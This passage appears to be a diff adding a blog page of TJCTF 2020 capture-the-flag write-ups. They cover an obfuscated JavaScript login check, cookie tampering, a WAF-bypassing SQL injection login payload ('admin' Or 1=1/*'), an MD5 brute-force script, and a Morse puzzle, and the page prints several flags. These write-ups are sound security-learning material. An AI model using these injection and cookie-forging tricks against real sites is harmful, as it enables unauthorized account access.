+            <span class="nx">data</span><span class="p">[</span><span class="s1">'push'</span><span class="p">](</span><span class="nx">data</span><span class="p">[</span><span class="s1">'shift'</span><span class="p">]());</span>
+        <span class="p">}</span>
+    <span class="p">};</span>
+    <span class="nx">_0x55c419</span><span class="p">(</span><span class="o">++</span><span class="nx">_0x31ce84</span><span class="p">);</span>
+<span class="p">}(</span><span class="nx">array_strings</span><span class="p">,</span> <span class="mh">0x1e7</span><span class="p">));</span>
+
+<span class="kd">var</span> <span class="nx">do_things</span> <span class="o">=</span> <span class="kd">function</span><span class="p">(</span><span class="nx">i</span><span class="p">,</span> <span class="nx">_0x31ce84</span><span class="p">)</span> <span class="p">{</span>
+    <span class="nx">i</span> <span class="o">=</span> <span class="nx">i</span> <span class="o">-</span> <span class="mh">0x0</span><span class="p">;</span>
+    <span class="k">return</span> <span class="nx">array_strings</span><span class="p">[</span><span class="nx">i</span><span class="p">];</span>
+<span class="p">};</span>
+
+<span class="nx">checkUsername</span> <span class="o">=</span> <span class="kd">function</span><span class="p">()</span> <span class="p">{</span>
+    <span class="nx">username</span> <span class="o">=</span> <span class="nb">document</span><span class="p">[</span><span class="nx">do_things</span><span class="p">(</span><span class="s1">'0x1'</span><span class="p">)](</span><span class="s1">'username'</span><span class="p">)[</span><span class="mh">0x0</span><span class="p">][</span><span class="s1">'value'</span><span class="p">];</span>
+    <span class="nx">password</span> <span class="o">=</span> <span class="nb">document</span><span class="p">[</span><span class="nx">do_things</span><span class="p">(</span><span class="s1">'0x1'</span><span class="p">)](</span><span class="s1">'password'</span><span class="p">)[</span><span class="mh">0x0</span><span class="p">][</span><span class="nx">do_things</span><span class="p">(</span><span class="s1">'0x3'</span><span class="p">)];</span>
+    <span class="nx">temp</span> <span class="o">=</span> <span class="nx">md5</span><span class="p">(</span><span class="nx">password</span><span class="p">)[</span><span class="nx">do_things</span><span class="p">(</span><span class="s1">'0x2'</span><span class="p">)]();</span>
+    <span class="k">if</span> <span class="p">(</span><span class="nx">username</span> <span class="o">==</span> <span class="nx">do_things</span><span class="p">(</span><span class="s1">'0x6'</span><span class="p">)</span> <span class="o">&amp;&amp;</span> <span class="nx">temp</span> <span class="o">==</span> <span class="nx">do_things</span><span class="p">(</span><span class="s1">'0x4'</span><span class="p">))</span> 
+        <span class="nx">alert</span><span class="p">(</span><span class="nx">do_things</span><span class="p">(</span><span class="s1">'0x0'</span><span class="p">)</span> <span class="o">+</span> <span class="nx">password</span> <span class="o">+</span> <span class="s1">'890898}'</span><span class="p">);</span>
+    <span class="k">else</span> 
+        <span class="nx">alert</span><span class="p">(</span><span class="nx">do_things</span><span class="p">(</span><span class="s1">'0x5'</span><span class="p">));</span>
+<span class="p">};</span>
+</code></pre></div></div>
+
+<p>We can see it it checking with the hash value in the <code class="highlighter-rouge">array_strings</code> array. Now solving the challenge was as easy as looking for the password hash in <a href="https://crackstation.net/">crackstation</a>.</p>
+
+<h2 id="sarah-palin-fanpage">Sarah Palin Fanpage</h2>
+
+<p align="center">
+  <img src="/images/CTF/TJCTF2020/sarah0.png" />
+</p>
+
+<p>In this challenge we must, somehow, be able to log in in the VIP area. The access is denied every time you try to access it.</p>
+
+<p align="center">
+  <img src="/images/CTF/TJCTF2020/sarah1.png" />
+</p>
+
+<p>In order to solve the challenge, I inspected the site’s cookies on my browser. There was a base64-encoded cookie called data.</p>
+
+<p align="center">
+  <img src="/images/CTF/TJCTF2020/sarah2.png" />
+</p>
+
+<p>The decoded text is easily identifiable since we’ve been told that in order to access the VIP area we must first like all of Sarah’s top 10 moments.</p>
+
+<p align="center">
+  <img src="/images/CTF/TJCTF2020/sarah3.png" />
+</p>
+
+<p>If you simply change all the <em>false</em> values in the decoded message to <em>true</em>, encode it back to base64 and replace the cookie’s value, you can access the VIP area.</p>
+
+<p align="center">
+  <img src="/images/CTF/TJCTF2020/sarah4.png" />
+</p>
+
+<h2 id="login-sequel">Login Sequel</h2>
+<p align="center">
+  <img src="/images/CTF/TJCTF2020/login_sequel0.png" />
+</p>
+
+<p>This challenge was a login panel vulnerable to SQL injection. However’ there was some filtering to bypass. (Thanks to <a href="https://twitter.com/jorge_ctf">Jorge</a>)</p>
+
+<p>After many tries, we realized the WAF is filtering the “-“ so we cannot comment with – and it was also filtering <code class="highlighter-rouge">AND</code>, <code class="highlighter-rouge">OR</code>, <code class="highlighter-rouge">and</code>, <code class="highlighter-rouge">or</code> but… it was not filtering mixed case operators: <code class="highlighter-rouge">AnD</code>, <code class="highlighter-rouge">aNd</code>, <code class="highlighter-rouge">Or</code>, <code class="highlighter-rouge">oR</code>.
+For</p>
+
+<p>In order to log in as admin and bypass the password check one expression like the following must be used: <code class="highlighter-rouge">admin' Or 1=1/*</code>, <code class="highlighter-rouge">admin' oR 1=1/*</code>, <code class="highlighter-rouge">admin' oR '1'='1'/*</code>, etc.</p>
+
+<p>The flag is: tjctf{W0w_wHa1_a_SqL1_exPeRt!}</p>
+
+<h1 id="crypto">Crypto</h1>
+<h2 id="titanic">Titanic</h2>
+
+<p align="center">
+  <img src="/images/CTF/TJCTF2020/titanic0.png" />
+</p>
+
+<p>This challenge didn’t require any special skill, just finding a script of Titanic and computing the hash of every single word until they match.</p>
+
+<p>The script we used was:</p>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="kn">import</span> <span class="nn">re</span>
+<span class="kn">import</span> <span class="nn">sys</span>
+<span class="kn">import</span> <span class="nn">hashlib</span>
+
+<span class="k">def</span> <span class="nf">main</span><span class="p">(</span><span class="n">path</span><span class="p">):</span>
+    <span class="n">data</span> <span class="o">=</span> <span class="n">read_file</span><span class="p">(</span><span class="n">path</span><span class="p">)</span>
+
+    <span class="k">for</span> <span class="n">word</span> <span class="ow">in</span> <span class="n">re</span><span class="o">.</span><span class="n">finditer</span><span class="p">(</span><span class="n">b</span><span class="s">'[a-zA-Z0-9</span><span class="se">\'</span><span class="s">]+'</span><span class="p">,</span> <span class="n">data</span><span class="p">):</span>
+        <span class="n">flag</span> <span class="o">=</span> <span class="n">b</span><span class="s">'tjctf{'</span> <span class="o">+</span> <span class="n">word</span><span class="o">.</span><span class="n">group</span><span class="p">(</span><span class="mi">0</span><span class="p">)</span><span class="o">.</span><span class="n">lower</span><span class="p">()</span> <span class="o">+</span> <span class="n">b</span><span class="s">'}'</span>
+        <span class="k">print</span><span class="p">(</span><span class="n">flag</span><span class="p">)</span>
+        <span class="k">if</span> <span class="n">hashlib</span><span class="o">.</span><span class="n">md5</span><span class="p">(</span><span class="n">flag</span><span class="p">)</span><span class="o">.</span><span class="n">hexdigest</span><span class="p">()</span> <span class="o">==</span> <span class="s">'9326ea0931baf5786cde7f280f965ebb'</span><span class="p">:</span>
+            <span class="k">print</span><span class="p">(</span><span class="n">flag</span><span class="o">.</span><span class="n">decode</span><span class="p">(</span><span class="s">'utf-8'</span><span class="p">))</span>
+            <span class="k">break</span>
+
+<span class="k">def</span> <span class="nf">read_file</span><span class="p">(</span><span class="n">path</span><span class="p">):</span>
+    <span class="k">with</span> <span class="nb">open</span><span class="p">(</span><span class="n">path</span><span class="p">,</span> <span class="s">'rb'</span><span class="p">)</span> <span class="k">as</span> <span class="n">f</span><span class="p">:</span>
+        <span class="k">return</span> <span class="n">f</span><span class="o">.</span><span class="n">read</span><span class="p">()</span>
+
+<span class="k">if</span> <span class="n">__name__</span> <span class="o">==</span> <span class="s">"__main__"</span><span class="p">:</span>
+    <span class="n">main</span><span class="p">(</span><span class="n">sys</span><span class="o">.</span><span class="n">argv</span><span class="p">[</span><span class="mi">1</span><span class="p">])</span>
+
+</code></pre></div></div>
+
+<p>The flag is: tjctf{marlborough’s}</p>
+
+<h2 id="tap-dancing">Tap Dancing</h2>
+
+<p align="center">
+  <img src="/images/CTF/TJCTF2020/tapdancing0.png" />
+</p>
+
+<p>This challenge was more of a guess work rather than technical skill. The file we’re given contains only a ternary number: 1101111102120222020120111110101222022221022202022211.</p>
+
+<p>The solution consists in translating the text to morse code. 0 is space, 1 is dash and 2 is dot.</p>
+
+<p>1101111102120222020120111110101222022221022202022211
+– —– .-. … . -. —– - -… ….- … . …–</p>
+
+<p>Translates to: m0rsen0tb4se3</p>
+
+<p>The flag is: tjctf{m0rsen0tb4se3}</p>
+
+
+        
+          <div id="disqus_thread"></div>
+  <script type="text/javascript">
+    var disqus_config = function () {
+      // Here is an example,
+      // this.page.url = "https://poanchen.github.io/blog/2017/07/27/how-to-add-disqus-to-your-jekyll-site";
+      this.page.url = "http://localhost:4000/ctfwriteups/TJCTF2020/index.html";
+      this.page.identifier = "/ctfwriteups/TJCTF2020/index.html";
+    };
+
+
+    (function() { // DON'T EDIT BELOW THIS LINE
+      var d = document, s = d.createElement('script');
+        s.src = 'https://razvioverflow.disqus.com/embed.js';
+      s.setAttribute('data-timestamp', +new Date());
+      (d.head || d.body).appendChild(s);
+    })();
+  </script>
+  <noscript>
+    Please enable JavaScript to view the <a href="https://disqus.com/?ref_noscript">comments powered by Disqus.</a>
+  </noscript>
+        
+      </section>
+    </div>
+  </body>
+</html>
